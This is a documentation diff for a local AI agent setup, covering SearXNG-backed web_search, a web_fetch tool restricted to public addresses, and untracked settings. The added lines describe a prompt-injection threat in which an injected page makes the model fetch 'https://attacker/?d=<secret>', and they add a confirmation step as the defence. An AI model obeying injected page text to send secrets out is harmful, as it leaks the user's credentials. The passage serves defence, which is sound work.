@@ -71,10 +71,13 @@ linked whole is `~/.pi/agent/extensions`, because everything in it is ours.
 Studio, which has no provider-side search, so `web_search` queries a SearXNG
 container (`pi/searxng/`) and `web_fetch` reads pages. `web_fetch` takes URLs
 from the model, so every hop must resolve to a public address, checked at
-connect time - a page cannot point it at `localhost` or the LAN. Start SearXNG
-with `docker compose -f pi/searxng/compose.yaml up -d`; its secret lives in an
-untracked `.env` that `./_setup.sh pi` generates. Docker Desktop's VM competes
-with the model for memory, so keep its limit low.
+connect time - a page cannot point it at `localhost` or the LAN. Pi does not
+ask before a tool call, so an injected page could make the model read a secret
+and fetch `https://attacker/?d=<secret>`. `web_fetch` therefore asks before it
+reads any URL that the user did not type and `web_search` did not return.
+Start SearXNG with `docker compose -f pi/searxng/compose.yaml up -d`; its
+secret lives in an untracked `.env` that `./_setup.sh pi` generates. Docker
+Desktop's VM competes with the model for memory, so keep its limit low.
 
 **`settings.json` is deliberately not tracked.** Claude Code owns that file and
 rewrites it in place - `/config`, `/model`, `/effort` and `/output-style` all write
